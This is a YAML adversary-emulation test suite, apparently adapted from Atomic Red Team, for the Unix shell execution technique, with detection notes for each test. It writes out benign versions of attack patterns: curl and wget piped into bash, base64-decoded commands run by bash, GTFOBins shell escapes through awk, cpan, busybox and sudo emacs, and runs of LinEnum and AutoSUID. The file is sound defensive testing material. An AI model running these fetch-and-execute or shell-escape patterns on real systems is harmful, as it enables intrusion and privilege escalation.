@@ -1,0 +1,711 @@
+attack_technique: T1059.004
+display_name: 'Command and Scripting Interpreter: Unix Shell'
+tactics:
+  - execution
+description: |
+  Adversaries run commands and scripts through Unix shells (sh, bash, zsh and others) on Linux, macOS, ESXi and network devices: one-liners, scripts dropped in /tmp, scripts piped straight from the internet, encoded commands, and shells spawned from other programs (awk, cpan, emacs, busybox) to escape restrictions.
+
+  Shells are everywhere, so detection relies on context: unusual parents, scripts from writable folders or pipes, and encoded payloads.
+defenses:
+  - Process telemetry with full command lines (auditd execve rules, an EDR agent).
+  - Mounting /tmp and /dev/shm noexec where workloads allow.
+tests:
+  - id: b111d45b-2d89-4651-a3ff-cdcdb4818c26
+    name: Shell script written to /tmp and run
+    description: Writes a two-line shell script to /tmp (an echo and a ping), makes it executable and runs it.
+    source:
+      type: art
+      art_guid: 7e7ac3ed-f795-4fa5-b711-09d6fbe9b873
+      art_name: Create and Execute Bash Shell Script
+      changes: The script is named simtest; success checks the script's echo appeared, so a failed ping (no internet)
+        does not fail the test; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      script_path:
+        description: Script to create.
+        type: path
+        default: /tmp/simtest-art.sh
+      host:
+        description: Host the script pings.
+        type: string
+        default: 8.8.8.8
+    execute:
+      shell: sh
+      command: |
+        sh -c "echo 'echo Hello from the Atomic Red Team' > #{script_path}" || exit 1
+        sh -c "echo 'ping -c 4 #{host}' >> #{script_path}"
+        chmod +x #{script_path} || exit 1
+        out=$(sh #{script_path})
+        echo "$out"
+        echo "$out" | grep -q "Hello from the Atomic Red Team" || exit 1
+    success_criteria: The script runs and prints its hello line.
+    cleanup:
+      shell: sh
+      command: rm -rf "#{script_path}"
+      verify: '[ ! -e "#{script_path}" ]'
+    analyst_notes:
+      triage: Shell processes and their command lines (auditd execve, EDR process telemetry), especially shells started
+        by unusual parents or reading scripts from /tmp or a pipe.
+      false_positives: Administrators and automation run shells constantly; context (parent, user, time) matters more
+        than the command.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: 21b670c6-a4a5-43e4-8b15-e5fc755ce7ca
+    name: Script piped from the internet into bash with curl and wget
+    description: Downloads a one-line script with curl and again with wget and pipes each straight into bash, the
+      'curl | bash' pattern. The script writes a line to /tmp/art-fish.txt.
+    source:
+      type: art
+      art_guid: d0c88567-803d-4dca-99b4-7ce65e7b257c
+      art_name: Command-Line Interface
+      changes: The script URL is pinned to a fixed ART commit instead of master; works when only one of curl and wget
+        is installed; success checks the script's file was written; cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_url:
+        description: Script to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1059.004/src/echo-art-fish.sh
+    dependencies:
+      - check: command -v curl >/dev/null 2>&1 || command -v wget >/dev/null 2>&1
+        shell: sh
+        description: curl or wget is installed
+    execute:
+      shell: sh
+      command: |
+        ok=0
+        if command -v curl >/dev/null 2>&1; then curl -sS #{remote_url} | bash && ok=1; fi
+        if command -v wget >/dev/null 2>&1; then wget --quiet -O - #{remote_url} | bash && ok=1; fi
+        [ $ok -eq 1 ] && [ -f /tmp/art-fish.txt ] || exit 1
+    success_criteria: The downloaded script runs and writes /tmp/art-fish.txt.
+    cleanup:
+      shell: sh
+      command: rm -rf "/tmp/art-fish.txt"
+      verify: '[ ! -e "/tmp/art-fish.txt" ]'
+    analyst_notes:
+      triage: curl or wget output piped into a shell (parent-child chain curl -> bash, or bash reading from a pipe).
+      false_positives: Software installers that use curl | bash.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: 462b9f16-cca5-42cd-a1f8-d4cb4cff7435
+    name: SUID binaries harvested with AutoSUID
+    description: Runs AutoSUID, which lists SUID binaries and flags the ones known to allow privilege escalation (GTFOBins).
+    source:
+      type: art
+      art_guid: 46274fc6-08a7-4956-861b-24cbbaa0503c
+      art_name: Harvest SUID executable files
+      changes: AutoSUID comes from the hash-pinned manifest (ART downloads it from the main branch into its own folder);
+        the exit code is the success check; nothing is left behind.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - tool: autosuid
+    execute:
+      shell: sh
+      command: |
+        bash "#{tool:autosuid}" || exit 1
+    success_criteria: AutoSUID runs and exits 0.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Shell processes and their command lines (auditd execve, EDR process telemetry), especially shells started
+        by unusual parents or reading scripts from /tmp or a pipe. find / -perm -4000 style searches.
+      false_positives: Security audits.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+      - https://github.com/IvanGlinkin/AutoSUID
+
+  - id: bc1d0303-c518-48cf-93dd-940cd64f2429
+    name: Host enumerated with LinEnum
+    description: Runs LinEnum, a widely used script that gathers system, user, network, service and privilege-escalation
+      information.
+    source:
+      type: art
+      art_guid: a2b35a63-9df1-4806-9a4d-5fe0500845f2
+      art_name: LinEnum tool execution
+      changes: LinEnum comes from the hash-pinned manifest; the exit code is the success check; nothing is left behind.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - tool: linenum
+    execute:
+      shell: sh
+      command: |
+        bash "#{tool:linenum}" || exit 1
+    success_criteria: LinEnum runs and exits 0.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Shell processes and their command lines (auditd execve, EDR process telemetry), especially shells started
+        by unusual parents or reading scripts from /tmp or a pipe. Bursts of discovery commands (id, uname, cat /etc/passwd,
+        find for SUID files) from one shell.
+      false_positives: Security audits.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+      - https://github.com/rebootuser/LinEnum
+
+  - id: 8eebe72a-659b-4439-ad11-80e6620b1ce9
+    name: Script created with mktemp and run
+    description: Creates a temporary file with mktemp, writes the id command into it and runs it with bash.
+    source:
+      type: art
+      art_guid: 8cd1947b-4a54-41fb-b5ea-07d0ace04f81
+      art_name: New script file in the tmp directory
+      changes: The file name is kept in a state file so cleanup can remove it (ART's cleanup runs in a new shell where
+        $TMPFILE is empty, so it never deleted anything); success checks id ran.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        TMPFILE=$(mktemp) || exit 1
+        echo "$TMPFILE" > /tmp/simtest-mktemp-path
+        echo "id" > "$TMPFILE"
+        bash "$TMPFILE" | grep -q "uid=" || exit 1
+    success_criteria: The script runs id.
+    cleanup:
+      shell: sh
+      command: '[ -f /tmp/simtest-mktemp-path ] && rm -f "$(cat /tmp/simtest-mktemp-path)"; true'
+      verify: '[ ! -f /tmp/simtest-mktemp-path ] || { [ ! -e "$(cat /tmp/simtest-mktemp-path)" ] && rm -f /tmp/simtest-mktemp-path;
+        }'
+    analyst_notes:
+      triage: Shell processes and their command lines (auditd execve, EDR process telemetry), especially shells started
+        by unusual parents or reading scripts from /tmp or a pipe. Scripts executed from /tmp.
+      false_positives: Administrators and automation run shells constantly; context (parent, user, time) matters more
+        than the command.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: 2ca8cbb2-1a0f-4867-8871-4d19056848a4
+    name: Current shell identified
+    description: Prints the name of the running shell and the SHELL environment variable.
+    source:
+      type: art
+      art_guid: 7b38e5cc-47be-44f0-a425-390305c76c17
+      art_name: What shell is running
+      changes: The exit code is the success check; nothing is changed.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        echo $0 || exit 1
+        if env | grep "SHELL" >/dev/null; then env | grep "SHELL"; fi
+        if printenv SHELL >/dev/null; then printenv SHELL; fi
+    success_criteria: The shell's name is printed.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Shell processes and their command lines (auditd execve, EDR process telemetry), especially shells started
+        by unusual parents or reading scripts from /tmp or a pipe.
+      false_positives: Administrators and automation run shells constantly; context (parent, user, time) matters more
+        than the command.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: c67276cc-c12d-49f5-8846-67e8612a39f9
+    name: Installed shells listed from /etc/shells
+    description: Reads /etc/shells to see which shells are installed.
+    source:
+      type: art
+      art_guid: bf23c7dc-1004-4949-8262-4c1d1ef87702
+      art_name: What shells are available
+      changes: The exit code is the success check; nothing is changed.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        cat /etc/shells
+    success_criteria: /etc/shells is printed.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Shell processes and their command lines (auditd execve, EDR process telemetry), especially shells started
+        by unusual parents or reading scripts from /tmp or a pipe.
+      false_positives: Administrators and automation run shells constantly; context (parent, user, time) matters more
+        than the command.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: 884a9413-4abd-48e1-8aa8-fcb463f61110
+    name: Loop run on the command line
+    description: Runs a short for loop on the command line, printing five lines a second apart.
+    source:
+      type: art
+      art_guid: b04ed73c-7d43-4dc8-b563-a2fc595cba1a
+      art_name: Command line scripts
+      changes: The exit code is the success check; nothing is changed.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        for i in $(seq 1 5); do echo "$i, Atomic Red Team was here!"; sleep 1; done
+    success_criteria: The loop prints five lines.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Shell processes and their command lines (auditd execve, EDR process telemetry), especially shells started
+        by unusual parents or reading scripts from /tmp or a pipe.
+      false_positives: Administrators and automation run shells constantly; context (parent, user, time) matters more
+        than the command.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: e934e989-c783-4362-a398-8a11561d8820
+    name: Base64-encoded command decoded and piped into bash
+    description: Encodes the id command in base64, then decodes it and pipes it into bash, as attackers do to hide
+      commands from simple command-line matching.
+    source:
+      type: art
+      art_guid: 5bec4cc8-f41e-437b-b417-33ff60acf9af
+      art_name: Obfuscated command line scripts
+      changes: ART's FreeBSD detection line also overwrote the decode command on FreeBSD; this version picks the commands
+        with if/else; success checks id's output.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        if [ "$(uname)" = "FreeBSD" ]; then encodecmd="b64encode -r -"; decodecmd="b64decode -r"; else encodecmd="base64 -w 0"; decodecmd="base64 -d"; fi
+        ART=$(echo -n "id" | $encodecmd) || exit 1
+        echo "\$ART=$ART"
+        out=$(echo -n "$ART" | $decodecmd | /bin/bash) || exit 1
+        echo "$out"
+        echo "$out" | grep -q "uid=" || exit 1
+    success_criteria: The decoded command runs and id prints the user.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Shell processes and their command lines (auditd execve, EDR process telemetry), especially shells started
+        by unusual parents or reading scripts from /tmp or a pipe. base64 -d piped into a shell.
+      false_positives: Some deployment scripts.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: c0638f47-44e2-4d41-a09c-7d9fe8823bac
+    name: Login shell of a new user changed with chsh
+    description: Creates a user, then changes its login shell with chsh, as attackers do to give a service or backdoor
+      account an interactive shell.
+    source:
+      type: art
+      art_guid: c7ac59cb-13cc-4622-81dc-6d2fee9bfac7
+      art_name: Change login shell
+      changes: The user is named simtest-art by default (ART uses art); skipped if the user already exists, so a real
+        account is never changed or deleted; cleanup removes the user and its home folder and is verified; success
+        checks /etc/passwd shows the new shell.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      username:
+        description: User to create and change.
+        type: string
+        default: simtest-art
+    dependencies:
+      - check: command -v chsh >/dev/null 2>&1
+        shell: sh
+        description: chsh is installed
+      - check: '! id "#{username}" >/dev/null 2>&1'
+        shell: sh
+        description: The user does not exist yet
+    execute:
+      shell: bash
+      command: |
+        if [ "$(uname)" = "FreeBSD" ]; then pw useradd "#{username}" -g wheel -s /bin/csh || exit 1; else useradd -s /bin/bash "#{username}" || exit 1; fi
+        grep "^#{username}:" /etc/passwd
+        chsh -s /bin/sh "#{username}" || exit 1
+        grep "^#{username}:" /etc/passwd | grep -q ":/bin/sh$" || exit 1
+    success_criteria: The user's shell in /etc/passwd is /bin/sh.
+    cleanup:
+      shell: bash
+      command: if [ "$(uname)" = "FreeBSD" ]; then rmuser -y "#{username}"; else userdel -r "#{username}" 2>/dev/null
+        || userdel "#{username}"; fi; true
+      verify: '! id "#{username}" >/dev/null 2>&1'
+    analyst_notes:
+      triage: useradd and chsh in auditd records (ADD_USER, USER_CHAUTHTOK) and /etc/passwd changes.
+      false_positives: Administrators managing accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: 50b7d7af-01ab-44d1-be50-59b114bdeff6
+    name: Command stored in an environment variable and piped into sh
+    description: Stores a command in an environment variable and pipes it into sh, a way to keep the command off the
+      command line.
+    source:
+      type: art
+      art_guid: bdaebd56-368b-4970-a523-f905ff4a8a51
+      art_name: Environment variable scripts
+      changes: Success checks the command's output; the variable ends with the shell, so nothing is cleaned up.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        export ART='echo "Atomic Red Team was here... T1059.004"'
+        echo $ART | /bin/sh | grep -q "Atomic Red Team was here" || exit 1
+    success_criteria: The stored command runs.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Shell processes and their command lines (auditd execve, EDR process telemetry), especially shells started
+        by unusual parents or reading scripts from /tmp or a pipe.
+      false_positives: Administrators and automation run shells constantly; context (parent, user, time) matters more
+        than the command.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: f4dc4779-ec14-4852-a801-90306c563c7c
+    name: Script that detects being piped into a shell
+    description: Downloads a script with curl and pipes it into bash. The script checks whether its output goes to
+      a terminal, the trick malicious installers use to behave differently when a user inspects them; it writes /tmp/art.txt
+      only when output is a terminal.
+    source:
+      type: art
+      art_guid: fca246a8-a585-4f28-a2df-6495973976a1
+      art_name: Detecting pipe-to-shell
+      changes: The URL is pinned to a fixed ART commit; the runner has no terminal, so the script takes its 'NOT being
+        piped' branch and ART's ls of /tmp/art.txt always failed; success checks the script ran and reported which
+        branch it took; cleanup is verified.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_url:
+        description: Script to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1059.004/src/pipe-to-shell.sh
+    dependencies:
+      - check: command -v curl >/dev/null 2>&1
+        shell: sh
+        description: curl is installed
+    execute:
+      shell: sh
+      command: |
+        cd /tmp || exit 1
+        out=$(curl -s #{remote_url} | bash) || exit 1
+        echo "$out"
+        echo "$out" | grep -q "piped" || exit 1
+    success_criteria: The script runs and reports whether it was piped.
+    cleanup:
+      shell: sh
+      command: rm -rf "/tmp/art.txt"
+      verify: '[ ! -e "/tmp/art.txt" ]'
+    analyst_notes:
+      triage: curl output piped into a shell.
+      false_positives: Software installers.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: 797d8e4d-355b-42e0-a045-6ea3198d096e
+    name: Kernel name, release and architecture listed
+    description: Runs uname -srm to get the kernel name, release and machine type, which attackers use to choose exploits.
+    source:
+      type: art
+      art_guid: 3a53734a-9e26-4f4b-ad15-059e767f5f14
+      art_name: Current kernel information enumeration
+      changes: The exit code is the success check; nothing is changed.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        uname -srm
+    success_criteria: uname prints the kernel information.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: Shell processes and their command lines (auditd execve, EDR process telemetry), especially shells started
+        by unusual parents or reading scripts from /tmp or a pipe.
+      false_positives: Administrators and automation run shells constantly; context (parent, user, time) matters more
+        than the command.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: ff819574-ea29-444e-b5aa-8508d99c8e5c
+    name: Shell spawned from awk
+    description: Uses awk's system() to start a shell, a GTFOBins technique for escaping restricted environments.
+    source:
+      type: art
+      art_guid: ee72b37d-b8f5-46a5-a9e7-0ff50035ffd5
+      art_name: Shell Creation using awk command
+      changes: Standard input is /dev/null so the spawned shell exits straight away instead of waiting in the background;
+        the exit code is the success check.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: sh
+      command: |
+        awk 'BEGIN {system("/bin/sh &")}' < /dev/null
+    success_criteria: awk starts the shell.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: awk, perl, python or similar starting /bin/sh (EDR process trees).
+      false_positives: Scripts that shell out from awk.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+      - https://gtfobins.github.io/gtfobins/awk/
+
+  - id: e88e5b85-ec77-4866-9bac-624470baf169
+    name: Shell spawned from cpan
+    description: Uses cpan's ! command to start a shell, a GTFOBins technique.
+    source:
+      type: art
+      art_guid: bcd4c2bc-490b-4f91-bd31-3709fe75bbdf
+      art_name: Creating shell using cpan command
+      changes: Skipped where cpan is not installed; standard input is a pipe that ends, so the spawned shell exits;
+        the exit code is the success check.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v cpan >/dev/null 2>&1
+        shell: sh
+        description: cpan is installed
+    execute:
+      shell: sh
+      command: |
+        echo '! exec "/bin/sh &"' | PERL_MM_USE_DEFAULT=1 cpan
+    success_criteria: cpan starts the shell.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: cpan or perl starting /bin/sh.
+      false_positives: Perl developers.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+      - https://gtfobins.github.io/gtfobins/cpan/
+
+  - id: 1ad7414f-5d42-487a-8dac-351174324e5d
+    name: Shell spawned with busybox
+    description: Starts a shell through busybox, common on embedded systems and containers.
+    source:
+      type: art
+      art_guid: ab4d04af-68dc-4fee-9c16-6545265b3276
+      art_name: Shell Creation using busybox command
+      changes: Skipped where busybox is missing; standard input is /dev/null so the shell exits straight away; the
+        exit code is the success check.
+    platforms:
+      - linux
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v busybox >/dev/null 2>&1
+        shell: sh
+        description: busybox is installed
+    execute:
+      shell: sh
+      command: |
+        busybox sh < /dev/null &
+        wait $! || exit 1
+    success_criteria: busybox starts a shell.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: busybox sh on hosts that do not normally use busybox.
+      false_positives: Embedded systems and minimal containers use busybox routinely.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+
+  - id: bd36d1ba-05d9-443d-85df-c9eba6201efd
+    name: Shell spawned from emacs
+    description: Uses emacs to start a shell, a GTFOBins technique that also works through sudo rules that allow emacs.
+    source:
+      type: art
+      art_guid: e0742e38-6efe-4dd4-ba5c-2078095b6156
+      art_name: emacs spawning an interactive system shell
+      changes: ART's emacs -nw needs a terminal, which the runner does not have, so emacs exits with an error; this
+        version runs emacs in batch mode and starts the shell with shell-command, which produces the same emacs-to-shell
+        process chain; skipped where emacs is not installed; success checks the shell ran id.
+    platforms:
+      - linux
+      - macos
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: command -v emacs >/dev/null 2>&1
+        shell: sh
+        description: emacs is installed
+    execute:
+      shell: sh
+      command: |
+        out=$(sudo emacs -Q --batch --eval '(princ (shell-command-to-string "/bin/sh -c id"))') || exit 1
+        echo "$out"
+        echo "$out" | grep -q "uid=" || exit 1
+    success_criteria: emacs starts a shell that runs id.
+    cleanup:
+      shell: sh
+      command: 'true'
+    analyst_notes:
+      triage: emacs starting /bin/sh, especially through sudo.
+      false_positives: Developers running shells inside emacs.
+    references:
+      - https://attack.mitre.org/techniques/T1059/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.004/T1059.004.yaml
+      - https://gtfobins.github.io/gtfobins/emacs/
